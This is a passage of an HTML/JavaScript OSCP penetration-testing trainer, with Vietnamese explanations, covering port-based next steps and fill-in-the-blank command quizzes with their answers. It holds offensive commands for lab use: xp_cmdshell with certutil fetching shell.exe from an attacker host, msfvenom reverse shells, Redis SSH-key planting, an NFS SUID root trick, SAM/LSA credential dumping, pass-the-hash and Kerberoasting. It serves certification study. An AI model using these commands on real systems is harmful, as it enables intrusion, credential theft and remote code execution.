@@ -1,0 +1,912 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OSCP Pentest Trainer</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:'Segoe UI',sans-serif;background:#0d1117;color:#e6edf3;min-height:100vh}
+h1{padding:14px 24px;background:#161b22;border-bottom:1px solid #30363d;font-size:1.1rem;display:flex;align-items:center;gap:10px}
+.tabs{display:flex;background:#161b22;border-bottom:1px solid #30363d}
+.tab{padding:9px 20px;cursor:pointer;font-size:.88rem;border-bottom:3px solid transparent;color:#8b949e;transition:.2s}
+.tab.active{color:#58a6ff;border-bottom-color:#58a6ff}.tab:hover{color:#e6edf3}
+.pane{display:none;padding:16px;max-width:1200px;margin:0 auto}.pane.active{display:block}
+
+/* ── Recon ── */
+.recon-grid{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+@media(max-width:720px){.recon-grid{grid-template-columns:1fr}}
+.box{background:#161b22;border:1px solid #30363d;border-radius:8px;padding:14px}
+.box h3{font-size:.78rem;color:#8b949e;margin-bottom:9px;text-transform:uppercase;letter-spacing:.06em}
+.ip-row{display:flex;gap:8px;margin-bottom:10px;flex-wrap:wrap}
+.ip-row input{background:#0d1117;border:1px solid #30363d;border-radius:5px;padding:6px 10px;color:#e6edf3;font-size:.88rem;flex:1;min-width:130px}
+.ip-row input:focus{outline:none;border-color:#58a6ff}
+.port-checks{display:flex;flex-wrap:wrap;gap:5px}
+.pc{display:flex;align-items:center;gap:4px;background:#0d1117;border:1px solid #30363d;border-radius:4px;padding:4px 9px;cursor:pointer;font-size:.78rem;user-select:none}
+.pc input{accent-color:#58a6ff;cursor:pointer}.pc:hover{border-color:#58a6ff}
+.pc.checked{border-color:#238636;background:#0f2318}
+.gen-btn{margin-top:10px;background:#238636;color:#fff;border:none;border-radius:5px;padding:8px 16px;cursor:pointer;font-size:.88rem;width:100%}.gen-btn:hover{background:#2ea043}
+.result-box{margin-top:14px}
+.result-box pre{background:#0d1117;border:1px solid #30363d;border-radius:5px;padding:12px;font-size:.8rem;line-height:1.65;overflow-x:auto;white-space:pre-wrap}
+.r-title{color:#f78166;font-weight:bold;font-size:.78rem;margin:10px 0 3px}
+.cpy-btn{float:right;background:#30363d;border:none;color:#8b949e;border-radius:3px;padding:2px 7px;font-size:.72rem;cursor:pointer}
+.cpy-btn:hover{background:#58a6ff;color:#fff}
+
+/* ── Trainer ── */
+.trainer-layout{display:grid;grid-template-columns:270px 1fr;gap:14px}
+@media(max-width:720px){.trainer-layout{grid-template-columns:1fr}}
+.sc-left{display:flex;flex-direction:column;gap:6px}
+.cf-row{display:flex;flex-wrap:wrap;gap:5px;margin-bottom:8px}
+.cf-btn{padding:3px 10px;border-radius:4px;border:1px solid #30363d;background:transparent;color:#8b949e;cursor:pointer;font-size:.74rem}
+.cf-btn.on{background:#21262d;color:#e6edf3;border-color:#58a6ff}
+.sc-list{max-height:calc(100vh - 190px);overflow-y:auto;display:flex;flex-direction:column;gap:4px;padding-right:2px}
+.sc-item{background:#161b22;border:1px solid #30363d;border-radius:5px;padding:8px 12px;cursor:pointer;font-size:.82rem;transition:.12s}
+.sc-item:hover{border-color:#58a6ff;background:#1c2230}.sc-item.on{border-color:#58a6ff;background:#0d1b2d}
+.sc-item .cat{font-size:.68rem;color:#8b949e;margin-bottom:2px}.sc-item .title{color:#e6edf3}
+.sc-item .output-badge{display:inline-block;background:#1a1f2e;border:1px solid #58a6ff;color:#58a6ff;font-size:.65rem;padding:0 5px;border-radius:3px;margin-left:4px;vertical-align:middle}
+
+/* panel */
+.tp{background:#161b22;border:1px solid #30363d;border-radius:8px;padding:16px}
+.sc-header{display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;gap:8px;flex-wrap:wrap}
+.sc-cat-tag{font-size:.72rem;color:#8b949e}
+.mode-row{display:flex;gap:6px}
+.mbtn{padding:4px 12px;border-radius:4px;border:1px solid #30363d;background:transparent;color:#8b949e;cursor:pointer;font-size:.78rem}
+.mbtn.on{background:#1f6feb;color:#fff;border-color:#1f6feb}
+
+/* output block */
+.terminal-out{background:#0a0e14;border:1px solid #3fb950;border-radius:6px;padding:12px 14px;font-family:'Consolas',monospace;font-size:.8rem;line-height:1.6;color:#9ed9a2;margin-bottom:12px;white-space:pre-wrap;overflow-x:auto}
+.terminal-out .hl{color:#ffa657;font-weight:bold}
+.terminal-out .ok{color:#3fb950;font-weight:bold}
+.terminal-out .err{color:#f78166}
+.terminal-out .dim{color:#6e7681}
+.out-label{font-size:.72rem;color:#3fb950;margin-bottom:4px;font-family:monospace}
+
+/* desc */
+.sc-desc{background:#0d1117;border-left:3px solid #58a6ff;padding:10px 13px;border-radius:0 5px 5px 0;margin-bottom:12px;font-size:.85rem;line-height:1.65}
+.sc-desc code{background:#21262d;padding:1px 5px;border-radius:3px;font-size:.83em;color:#a5d6ff}
+
+/* breakdown table */
+.ann{width:100%;border-collapse:collapse;font-size:.8rem;margin:8px 0;border:1px solid #21262d;border-radius:4px;overflow:hidden}
+.ann th{background:#1c2230;padding:5px 8px;text-align:left;color:#8b949e;font-weight:normal}
+.ann td{padding:5px 8px;border-top:1px solid #21262d;vertical-align:top}
+.ann td:first-child{font-family:monospace;color:#a5d6ff;white-space:nowrap}
+.ann td:nth-child(2){color:#ffa657;font-weight:bold;white-space:nowrap}
+.ann .w{color:#f78166;font-weight:bold}
+.tip{background:#0f2318;border-left:3px solid #3fb950;padding:5px 10px;border-radius:0 4px 4px 0;font-size:.8rem;margin-top:7px;color:#9ed9a2}
+.warn{background:#1f1500;border-left:3px solid #ffa657;padding:5px 10px;border-radius:0 4px 4px 0;font-size:.8rem;margin-top:7px;color:#ffa657}
+
+/* cmd fill-in */
+.cmd-wrap{font-family:'Consolas',monospace;font-size:.88rem;background:#0d1117;border:1px solid #30363d;border-radius:5px;padding:12px 14px;margin-bottom:12px;line-height:2.2;word-break:break-all}
+.sp{color:#e6edf3}
+.blank{display:inline-flex;align-items:center;position:relative}
+.blank input{border:none;border-bottom:2px solid #58a6ff;background:transparent;color:#ffa657;font-family:inherit;font-size:inherit;padding:0 3px 1px;outline:none;text-align:center;min-width:50px}
+.blank input.free-type{border-bottom-color:#ffa657}
+.blank input.ok{border-color:#3fb950;color:#3fb950}
+.blank input.err{border-color:#f78166;color:#f78166;background:#1a0808}
+.hint-pop{display:none;position:absolute;bottom:calc(100% + 5px);left:50%;transform:translateX(-50%);background:#21262d;border:1px solid #30363d;border-radius:4px;padding:4px 9px;font-size:.72rem;white-space:nowrap;color:#8b949e;pointer-events:none;z-index:20;font-family:'Segoe UI',sans-serif}
+.blank input:focus~.hint-pop{display:block}
+
+/* buttons */
+.btn-row{display:flex;gap:7px;flex-wrap:wrap}
+.btn{border:none;border-radius:5px;padding:7px 15px;cursor:pointer;font-size:.82rem;font-weight:500}
+.b-check{background:#1f6feb;color:#fff}.b-check:hover{background:#388bfd}
+.b-ans{background:#21262d;color:#8b949e}.b-ans:hover{color:#e6edf3}
+.b-next{background:#238636;color:#fff}.b-next:hover{background:#2ea043}
+.b-rst{background:#21262d;color:#8b949e}.b-rst:hover{color:#e6edf3}
+
+/* feedback */
+.fb{margin-top:10px;padding:9px 13px;border-radius:5px;font-size:.82rem;line-height:1.6;display:none}
+.fb.ok{background:#0f2318;border:1px solid #3fb950;color:#3fb950;display:block}
+.fb.err{background:#1a0808;border:1px solid #f78166;color:#f78166;display:block}
+.fb code{background:rgba(255,255,255,.1);padding:1px 5px;border-radius:3px;font-size:.85em}
+.full-ans{font-family:monospace;background:#0f2318;border:1px solid #3fb950;border-radius:5px;padding:11px 13px;font-size:.85rem;margin-top:9px;color:#3fb950;display:none;word-break:break-all;white-space:pre-wrap}
+</style>
+</head>
+<body>
+<h1><span>🎯</span> OSCP Pentest Trainer — Command Practice</h1>
+<div class="tabs">
+  <div class="tab active" onclick="showTab('recon',this)">🔍 Recon → Next Steps</div>
+  <div class="tab" onclick="showTab('trainer',this)">✍️ Command Fill-In</div>
+</div>
+
+<!-- ═══ TAB 1: RECON ═══ -->
+<div class="pane active" id="pane-recon">
+<div class="recon-grid">
+<div>
+  <div class="box">
+    <h3>🎯 Target</h3>
+    <div class="ip-row"><input id="r-ip" placeholder="IP Target (vd: 192.168.1.20)"></div>
+    <h3>Ports / Services tìm được</h3>
+    <div class="port-checks" id="port-checks"></div>
+    <button class="gen-btn" onclick="generate()">▶ Generate Next Steps</button>
+  </div>
+  <div class="box" style="margin-top:12px">
+    <h3>📋 Paste nmap output</h3>
+    <textarea id="nmap-paste" style="width:100%;background:#0d1117;border:1px solid #30363d;border-radius:5px;padding:9px;color:#e6edf3;font-size:.78rem;font-family:monospace;min-height:90px;resize:vertical" placeholder="Paste output nmap...&#10;80/tcp   open  http&#10;445/tcp  open  microsoft-ds"></textarea>
+    <button class="gen-btn" style="margin-top:7px" onclick="parseNmap()">🔎 Parse Nmap</button>
+  </div>
+</div>
+<div>
+  <div class="box"><h3>⚡ Next Commands</h3>
+    <div class="result-box" id="r-result"><p style="color:#8b949e;font-size:.85rem">← Chọn ports và nhấn Generate</p></div>
+  </div>
+</div>
+</div>
+</div>
+
+<!-- ═══ TAB 2: TRAINER ═══ -->
+<div class="pane" id="pane-trainer">
+<div class="trainer-layout">
+<div class="sc-left">
+  <div class="cf-row" id="cf-row"></div>
+  <div class="sc-list" id="sc-list"></div>
+</div>
+<div class="tp" id="tp"><p style="color:#8b949e;font-size:.85rem">← Chọn scenario để bắt đầu</p></div>
+</div>
+</div>
+
+<script>
+// ════════════════════════════════════════════════════════
+// RECON DATA
+// ════════════════════════════════════════════════════════
+const PORTS = [
+  {id:'21',label:'21 FTP',icon:'📂'},{id:'22',label:'22 SSH',icon:'🔑'},
+  {id:'23',label:'23 Telnet',icon:'💻'},{id:'25',label:'25 SMTP',icon:'📧'},
+  {id:'53',label:'53 DNS',icon:'🌐'},{id:'80',label:'80 HTTP',icon:'🌍'},
+  {id:'88',label:'88 Kerberos',icon:'🎫'},{id:'110',label:'110 POP3',icon:'📬'},
+  {id:'111',label:'111 RPC',icon:'🔧'},{id:'135',label:'135 RPC',icon:'🪟'},
+  {id:'139',label:'139 NetBIOS',icon:'📁'},{id:'389',label:'389 LDAP',icon:'📒'},
+  {id:'443',label:'443 HTTPS',icon:'🔒'},{id:'445',label:'445 SMB',icon:'🗂️'},
+  {id:'873',label:'873 rsync',icon:'🔄'},{id:'1433',label:'1433 MSSQL',icon:'🗄️'},
+  {id:'2049',label:'2049 NFS',icon:'📦'},{id:'3306',label:'3306 MySQL',icon:'🗄️'},
+  {id:'3389',label:'3389 RDP',icon:'🖥️'},{id:'5432',label:'5432 PgSQL',icon:'🗄️'},
+  {id:'5985',label:'5985 WinRM',icon:'⚙️'},{id:'6379',label:'6379 Redis',icon:'🟥'},
+  {id:'8080',label:'8080 HTTP-alt',icon:'🌐'},{id:'9200',label:'9200 Elastic',icon:'🔍'},
+];
+
+const NEXT = {
+  '21':{title:'📂 FTP (21)',steps:[
+`# 1. Anonymous login
+ftp {IP}
+# user: anonymous   pass: (Enter) → "230 Login successful"
+ftp> ls -la
+ftp> binary        # BẮT BUỘC trước tải exe/zip/php!
+ftp> get filename  # download
+ftp> put shell.php # nếu write-access → upload webshell!`,
+`# 2. Brute force FTP
+hydra -L users.txt -P rockyou.txt ftp://{IP} -t 4`,
+`# Sau khi có file → tìm creds → thử SSH/SMB/web`]},
+  '22':{title:'🔑 SSH (22)',steps:[
+`# 1. Dùng creds tìm được
+ssh user@{IP}
+ssh -i id_rsa user@{IP}  # nếu có private key
+# Check version: nc {IP} 22 → "SSH-2.0-OpenSSH_7.2p2" → tra CVE`,
+`# 2. Brute force
+hydra -L users.txt -P rockyou.txt ssh://{IP} -t 4`,
+`# 3. SSH key privesc
+find /home -name "id_rsa" 2>/dev/null  # → ssh2john → crack`]},
+  '53':{title:'🌐 DNS (53)',steps:[
+`# Zone Transfer → thu thập tất cả subdomain
+dig axfr @{IP} domain.local
+# → web.corp.local, db.corp.local → thêm vào /etc/hosts`,
+`gobuster dns -d domain.local -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r {IP}`]},
+  '80':{title:'🌍 HTTP (80)',steps:[
+`# 1. Fingerprint
+whatweb http://{IP}
+curl -sI http://{IP}  # → Server header, X-Powered-By
+# "Apache 2.4.49" → CVE-2021-41773; "WordPress" → wpscan`,
+`# 2. Directory bruteforce
+gobuster dir -u http://{IP} -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak -t 20
+feroxbuster -u http://{IP} -t 20 --depth 2 -x php,txt`,
+`# 3. .git exposure → source code leak!
+curl http://{IP}/.git/HEAD
+# → "ref: refs/heads/master" → git-dumper http://{IP}/.git/ /tmp/gitdump/
+# cd /tmp/gitdump && git log --oneline → git show HASH → tìm creds bị xóa`,
+`# 4. VHOST enum
+ffuf -u http://{IP} -H "Host: FUZZ.domain.com" -w /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt -fs SIZE`]},
+  '443':{title:'🔒 HTTPS (443)',steps:[
+`openssl s_client -connect {IP}:443 | head -20  # → CN=admin.corp.local
+gobuster dir -u https://{IP} -w /usr/share/wordlists/dirb/common.txt -k  # -k = ignore SSL`]},
+  '88':{title:'🎫 Kerberos (88) ← DC!',steps:[
+`kerbrute userenum -d corp.local --dc {IP} /usr/share/wordlists/seclists/Usernames/Names/names.txt`,
+`# AS-REP Roast (không cần creds)
+impacket-GetNPUsers corp.local/ -dc-ip {IP} -no-pass -usersfile users.txt -format hashcat -outputfile asrep.txt
+hashcat -m 18200 asrep.txt rockyou.txt`,
+`# Kerberoast (cần 1 user hợp lệ)
+impacket-GetUserSPNs corp.local/user:pass -dc-ip {IP} -request -outputfile kerb.txt
+hashcat -m 13100 kerb.txt rockyou.txt`,
+`# BloodHound
+bloodhound-python -u user -p pass -ns {IP} -d corp.local -c All`]},
+  '389':{title:'📒 LDAP (389)',steps:[
+`ldapsearch -x -H ldap://{IP} -b "DC=corp,DC=local" "(objectClass=person)" | grep -i "description\\|pass"
+# → description field thường chứa password!`,
+`ldapdomaindump -u 'corp.local\\user' -p 'pass' {IP} -o /tmp/ldap/`]},
+  '445':{title:'🗂️ SMB (445)',steps:[
+`# 1. Anonymous enum
+smbclient -L //{IP}/ -N
+smbmap -H {IP} -u '' -p ''
+netexec smb {IP} --shares -u '' -p ''`,
+`# 2. Browse share
+smbclient //{IP}/ShareName -N
+smbclient> ls; cd Dir; get file.txt
+smbclient> recurse ON; mget *   # download all`,
+`# 3. Với creds
+netexec smb {IP} -u username -p password --shares --rid-brute`,
+`# 4. Pwn3d! → dump ngay
+netexec smb {IP} -u Administrator -p 'Pass' --sam   # local hashes
+netexec smb {IP} -u Administrator -p 'Pass' --lsa   # LSA secrets`]},
+  '1433':{title:'🗄️ MSSQL (1433)',steps:[
+`impacket-mssqlclient sa:@{IP}
+impacket-mssqlclient sa:sa@{IP}
+# SQL> EXEC xp_cmdshell 'whoami';  ← RCE nếu sysadmin
+# SQL> EXEC xp_cmdshell 'certutil -urlcache -split -f http://KALI/shell.exe C:\\temp\\s.exe';`]},
+  '2049':{title:'📦 NFS (2049)',steps:[
+`showmount -e {IP}
+# → /home/user *(rw,no_root_squash)  ← NGUY HIỂM!
+mkdir /tmp/nfs && mount -t nfs {IP}:/home/user /tmp/nfs -o nolock
+ls -la /tmp/nfs/   # → tìm SSH keys, .bash_history
+# no_root_squash: cp /bin/bash /tmp/nfs/bash; chmod +s /tmp/nfs/bash
+# [TARGET] /tmp/nfs/bash -p → root!`]},
+  '3306':{title:'🗄️ MySQL (3306)',steps:[
+`mysql -h {IP} -u root -p  # thử blank, root, password...
+mysql> SHOW DATABASES; USE dbname; SELECT * FROM users;`]},
+  '3389':{title:'🖥️ RDP (3389)',steps:[
+`xfreerdp /v:{IP} /u:Administrator /p:'Password123' /cert-ignore /dynamic-resolution
+# Pass-the-Hash: xfreerdp /v:{IP} /u:Administrator /pth:NTLM_HASH /cert-ignore`]},
+  '5985':{title:'⚙️ WinRM (5985)',steps:[
+`evil-winrm -i {IP} -u Administrator -p 'Password123'
+evil-winrm -i {IP} -u Administrator -H NTLM_HASH
+# [evil-winrm] whoami /priv; ipconfig /all; upload winpeas.exe`]},
+  '6379':{title:'🟥 Redis (6379)',steps:[
+`redis-cli -h {IP}
+> INFO server; KEYS *; GET keyname
+# Attack: config set dir /root/.ssh/ → config set dbfilename authorized_keys
+# → set x "\\n$(cat ~/.ssh/id_rsa.pub)\\n" → save → ssh root@{IP}`]},
+  '873':{title:'🔄 rsync (873)',steps:[
+`rsync rsync://{IP}/
+rsync -av rsync://{IP}/share_name /tmp/rsync/`]},
+  '8080':{title:'🌐 HTTP-alt (8080)',steps:[
+`whatweb http://{IP}:8080; gobuster dir -u http://{IP}:8080 -w /usr/share/wordlists/dirb/common.txt -x jsp
+# Tomcat: http://{IP}:8080/manager/html → admin:s3cret → upload WAR
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=KALI LPORT=4444 -f war -o s.war`]},
+};
+
+// ════════════════════════════════════════════════════════
+// SCENARIO ENGINE
+// ════════════════════════════════════════════════════════
+// Template: {answer|hint} = exact  {answer|hint|free} = any value  {answer|hint|flag} = check only flag part
+function makeCmd(t) {
+  const parts = []; let i = 0;
+  while (i < t.length) {
+    const s = t.indexOf('{', i);
+    if (s === -1) { parts.push({text: t.slice(i)}); break; }
+    if (s > i) parts.push({text: t.slice(i, s)});
+    const e = t.indexOf('}', s);
+    const inner = t.slice(s+1, e).split('|');
+    const [answer, hint, type='exact', accs=''] = inner;
+    const accepts = accs ? accs.split(',') : [];
+    parts.push({blank:true, answer, hint:hint||answer, type, accepts});
+    i = e + 1;
+  }
+  return parts;
+}
+
+function isOK(val, p) {
+  const v = val.trim(), a = p.answer.trim();
+  if (!v) return false;
+  if (p.type === 'free') return v.length > 0;
+  if (p.type === 'flag') {
+    // Extract flag word (e.g., "-oN" from "-oN scan.txt", "--min-rate" from "--min-rate 5000")
+    const flag = a.split(/[\s=]/)[0];
+    return v.toLowerCase().startsWith(flag.toLowerCase());
+  }
+  // exact (case-insensitive, ignore extra spaces)
+  const n = s => s.toLowerCase().replace(/\s+/g,' ').trim();
+  if (n(v) === n(a)) return true;
+  if (p.accepts.some(x => n(v) === n(x))) return true;
+  return false;
+}
+
+// ════════════════════════════════════════════════════════
+// CATEGORIES
+// ════════════════════════════════════════════════════════
+const CATS = {
+  output:'📟 Output→Next', pivot:'🔀 Pivot', smb:'🗂️ SMB',
+  ftp:'📂 FTP', crack:'🔐 Crack', ad:'🏰 AD', enum:'🔍 Enum',
+};
+
+// ════════════════════════════════════════════════════════
+// SCENARIOS
+// ════════════════════════════════════════════════════════
+const SC = [
+
+// ─────────────────────────────────────
+// OUTPUT → NEXT STEP (12 scenarios)
+// ─────────────────────────────────────
+{id:'o1', cat:'output', title:'nmap → SMB enum',
+ output:`<span class="dim">$ nmap -sV -sC -Pn 192.168.1.20</span>
+<span class="ok">Nmap scan report for 192.168.1.20</span>
+PORT     STATE SERVICE         VERSION
+22/tcp   open  ssh             OpenSSH 8.9
+80/tcp   open  http            Apache 2.4.52
+<span class="hl">445/tcp  open  microsoft-ds    Windows Server 2019</span>
+5985/tcp open  wsman           Microsoft HTTPAPI`,
+ desc:`Target <code>192.168.1.20</code> có <code>445/tcp open</code> → SMB! Bước đầu: liệt kê shares bằng null session (không cần password).`,
+ cmd: makeCmd(`smbclient -L //{192.168.1.20|IP Target — thấy ở dòng "scan report for"} {-N|no password / null session}`)
+},
+
+{id:'o2', cat:'output', title:'smbclient -L → kết nối share',
+ output:`<span class="dim">$ smbclient -L //192.168.1.20/ -N</span>
+	Sharename       Type      Comment
+	---------       ----      -------
+	IPC$            IPC       Remote IPC
+	<span class="hl">Backup          Disk      Company Backups</span>
+	ADMIN$          Disk      Remote Admin
+	C$              Disk      Default share`,
+ desc:`Target <code>192.168.1.20</code> — thấy share <code>Backup</code>. Kết nối vào bằng creds <code>john / Welcome1</code>.`,
+ cmd: makeCmd(`smbclient //{192.168.1.20|IP Target}/{Backup|tên share} {-U john%Welcome1|-U user%pass}`)
+},
+
+{id:'o3', cat:'output', title:'netexec Pwn3d! → dump SAM',
+ output:`SMB  192.168.1.20  445  WIN-TARGET  [*] Windows Server 2019
+SMB  192.168.1.20  445  WIN-TARGET  [+] corp\\Administrator:Password123 <span class="ok">(Pwn3d!)</span>`,
+ desc:`<span style="color:#ffa657"><b>Pwn3d!</b></span> = có quyền admin! Dump local password hashes từ SAM database ngay.`,
+ cmd: makeCmd(`netexec smb {192.168.1.20|IP Target} -u Administrator -p Password123 {--sam|dump SAM database}`)
+},
+
+{id:'o4', cat:'output', title:'ifconfig dual-homed → pivot!',
+ output:`<span class="dim">victim@server:~$</span> ip a
+eth0: flags=4163  mtu 1500
+      inet <span class="hl">10.10.10.10</span>/24  ← Kali thấy
+eth1: flags=4163  mtu 1500
+      inet <span class="hl">192.168.1.10</span>/24  ← mạng mới! Kali không thấy`,
+ desc:`Victim <b>dual-homed</b>! Có 2 card mạng. Kali không reach được <code>192.168.1.0/24</code>. Cần setup pivot. Chạy Chisel server trên Kali (port <code>8989</code>):`,
+ cmd: makeCmd(`./chisel server {-p 8989|port lắng nghe|free} {--reverse|cho phép PIVOT kết nối về} {--socks5|enable SOCKS5 proxy}`)
+},
+
+{id:'o5', cat:'output', title:'Chisel connected → proxychains nmap',
+ output:`<span class="dim">kali@kali:~$</span> ./chisel server -p 8989 --reverse --socks5
+2024/01/15 10:23:41 server: Listening on http://0.0.0.0:8989
+<span class="ok">2024/01/15 10:23:52 server: session#1 Connected (10.10.10.10:52341)</span>`,
+ desc:`Tunnel lên! <code>session#1 Connected</code>. Scan subnet <code>192.168.1.0/24</code> tìm Windows (port 445, 3389, 5985) qua proxychains.<br><div class="warn">⚠️ Qua proxychains bắt buộc dùng <code>-sT</code> (không phải <code>-sS</code>) và <code>-Pn</code></div>`,
+ cmd: makeCmd(`proxychains nmap {-sT|TCP connect — không dùng -sS qua proxy!} {-Pn|skip ping} {--open|chỉ port mở} {-p 445,3389,5985|common Windows ports} 192.168.1.0/24`)
+},
+
+{id:'o6', cat:'output', title:'gobuster → .git exposed → dump',
+ output:`<span class="dim">$ gobuster dir -u http://192.168.1.20 -w common.txt -x php,txt</span>
+/admin                (Status: 301) [Size: 320]
+<span class="hl">/.git                 (Status: 200) [Size: 23]</span>
+/backup               (Status: 403) [Size: 290]
+/login.php            (Status: 200) [Size: 1240]`,
+ desc:`Target <code>http://192.168.1.20</code> — <code>/.git</code> exposed! Dump toàn bộ source code về (tìm creds bị xóa trong git history):`,
+ cmd: makeCmd(`git-dumper http://192.168.1.20/.git/ {/tmp/gitdump/|thư mục output|free}`)
+},
+
+{id:'o7', cat:'output', title:'john crack xong → dùng password',
+ output:`<span class="dim">$ john --show hash.txt    # hash lấy từ /etc/shadow của 192.168.1.20</span>
+student:Password123:1001:1001::/home/student:/bin/bash
+
+1 password hash cracked, 0 left`,
+ desc:`John crack ra <code>student:Password123</code>. Thử SSH vào target <code>192.168.1.20</code> bằng creds này:`,
+ cmd: makeCmd(`ssh {student|username từ john output} @{192.168.1.20|IP Target}`)
+},
+
+{id:'o8', cat:'output', title:'secretsdump → Pass-the-Hash WinRM',
+ output:`<span class="dim">$ impacket-secretsdump corp.local/Administrator:Password123@192.168.1.20</span>
+<span class="dim">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span>
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:<span class="hl">8846f7eaee8fb117ad06bdd830b7586c</span>:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::`,
+ desc:`Dump từ <code>192.168.1.20</code>. Có NTLM hash của Administrator: <code>8846f7eaee8fb117ad06bdd830b7586c</code>. <b>Không cần crack</b> — Pass-the-Hash WinRM:`,
+ cmd: makeCmd(`evil-winrm -i 192.168.1.20 -u Administrator {-H 8846f7eaee8fb117ad06bdd830b7586c|-H = Hash (thay cho -p)}`)
+},
+
+{id:'o9', cat:'output', title:'FTP ls → download binary',
+ output:`<span class="dim">$ ftp 10.10.10.10</span>
+<span class="dim">ftp> anonymous / (Enter) → 230 Login successful</span>
+<span class="dim">ftp></span> ls -la
+drwxr-xr-x    2 ftp   ftp   4096 Jan 15 notes.txt
+<span class="hl">-rwxr-xr-x    1 ftp   ftp   524288 Jan 15 backup.exe</span>
+-rw-r--r--    1 ftp   ftp     256 Jan 15 readme.txt`,
+ desc:`FTP server <code>10.10.10.10</code> — Thấy <code>backup.exe</code> (file nhị phân). <span style="color:#f78166"><b>BẮT BUỘC</b></span> đổi sang binary mode trước khi tải — không thì file bị corrupt!`,
+ cmd: makeCmd(`ftp> {binary|đổi sang binary mode — BẮT BUỘC cho exe/zip/php!}
+ftp> {get backup.exe|tải file về Kali}`)
+},
+
+{id:'o10', cat:'output', title:'Ligolo agent joined → start tunnel',
+ output:`<span class="dim">$ sudo ./proxy -selfcert -laddr 0.0.0.0:443</span>
+<span class="dim">INFO[0000] Ligolo-ng proxy listening on 0.0.0.0:443</span>
+<span class="ok">INFO[0012] agent joined. name=PIVOT remote=10.10.10.10:52341</span>
+ligolo-ng »`,
+ desc:`PIVOT <code>10.10.10.10</code> đã kết nối! Các lệnh trong console để xem interfaces của PIVOT rồi start tunnel:`,
+ cmd: makeCmd(`ligolo-ng » {session|chọn agent session}
+ligolo-ng » {ifconfig|xem card mạng PIVOT — tìm subnet mới}
+ligolo-ng » {start|bắt đầu tunnel}`)
+},
+
+{id:'o11', cat:'output', title:'spray → Pwn3d WEB01 → LSA dump',
+ output:`SMB  192.168.1.10  445  SERVER01  <span class="err">[-] corp\\Administrator:Summer2023!</span>
+SMB  192.168.1.20  445  DC01      <span class="err">[-] corp\\Administrator:Summer2023!</span>
+SMB  192.168.1.30  445  WEB01     <span class="ok">[+] corp\\Administrator:Summer2023! (Pwn3d!)</span>`,
+ desc:`WEB01 (192.168.1.30) Pwn3d! LSA secrets đôi khi chứa domain creds (service accounts, scheduled tasks):`,
+ cmd: makeCmd(`netexec smb 192.168.1.30 -u Administrator -p 'Summer2023!' {--lsa|dump LSA secrets — có thể có domain creds!}`)
+},
+
+{id:'o12', cat:'output', title:'Kerberoast hash → hashcat mode',
+ output:`<span class="dim">$ impacket-GetUserSPNs corp.local/john:Welcome1 -dc-ip 172.16.1.5 -request</span>
+<span class="hl">$krb5tgs$23$*svc_mssql$CORP.LOCAL$corp.local/svc_mssql*$1a2b3c4d...</span>`,
+ desc:`TGS hash của <code>svc_mssql</code> từ DC <code>172.16.1.5</code>. Lưu vào <code>kerb.txt</code>. Mode hashcat là <b>13100</b> (nhầm với 18200 AS-REP là phổ biến!):`,
+ cmd: makeCmd(`hashcat {-m 13100|Kerberoast TGS — KHÔNG phải 18200!} kerb.txt {rockyou.txt|wordlist}`)
+},
+
+// ─────────────────────────────────────
+// PIVOT (14 scenarios, enhanced descriptions)
+// ─────────────────────────────────────
+{id:1, cat:'pivot', title:'SSH -L: Tunnel 1 port về Kali',
+ desc:`<b>Topology:</b> Kali <code>10.10.10.5</code> ──SSH──▶ PIVOT <code>10.10.10.10</code> (student) ──▶ TARGET <code>192.168.1.20:80</code><br><br>
+<table class="ann">
+<tr><th>Vị trí lệnh</th><th>Giá trị</th><th>Giải thích</th></tr>
+<tr><td><code>LOCAL_PORT</code></td><td>8080</td><td>Port mở trên Kali — <em>tự chọn 1024-65535</em></td></tr>
+<tr><td><code>TARGET_IP</code></td><td>192.168.1.20</td><td class="w">⚠️ IP mà PIVOT thấy được — không phải IP Kali thấy!</td></tr>
+<tr><td><code>TARGET_PORT</code></td><td>80</td><td>Port service trên TARGET</td></tr>
+<tr><td><code>USER</code></td><td>student</td><td>Username SSH trên PIVOT</td></tr>
+<tr><td><code>PIVOT_IP</code></td><td>10.10.10.10</td><td>IP PIVOT — Kali SSH đến đây</td></tr>
+</table>
+<div class="tip">✅ Sau khi chạy: <code>curl localhost:8080</code> từ Kali = xem web <code>192.168.1.20:80</code></div>
+<div class="warn">⚠️ Lệnh chạy TRÊN KALI. PIVOT phải reach được 192.168.1.20!</div>`,
+ cmd: makeCmd(`ssh -L {8080|port Kali tự chọn|free}:{192.168.1.20|IP TARGET (PIVOT thấy!)}:{80|port service TARGET} {student|user SSH trên PIVOT}@{10.10.10.10|IP PIVOT}`)
+},
+
+{id:2, cat:'pivot', title:'SSH -L: Tunnel WinRM port 5985',
+ desc:`<b>Topology:</b> Kali ──SSH──▶ PIVOT <code>10.10.10.10</code> (svc) ──▶ TARGET <code>192.168.1.20:5985</code><br><br>
+<table class="ann">
+<tr><th>Vị trí</th><th>Điền</th><th>Giải thích</th></tr>
+<tr><td><code>LOCAL_PORT</code></td><td>5985</td><td>Dùng cùng port 5985 cho dễ nhớ (tự chọn)</td></tr>
+<tr><td><code>TARGET_IP</code></td><td>192.168.1.20</td><td class="w">⚠️ PIVOT phải thấy được TARGET này</td></tr>
+<tr><td><code>TARGET_PORT</code></td><td>5985</td><td>WinRM port cố định</td></tr>
+<tr><td><code>USER</code></td><td>svc</td><td>User SSH trên PIVOT</td></tr>
+<tr><td><code>PIVOT_IP</code></td><td>10.10.10.10</td><td>IP PIVOT</td></tr>
+</table>
+<div class="tip">✅ evil-winrm -i <b>127.0.0.1</b> -u Administrator -p 'Pass' (không cần proxychains!)</div>`,
+ cmd: makeCmd(`ssh -L {5985|port WinRM trên Kali}:{192.168.1.20|IP TARGET}:{5985|WinRM port} {svc|user PIVOT}@{10.10.10.10|IP PIVOT}`)
+},
+
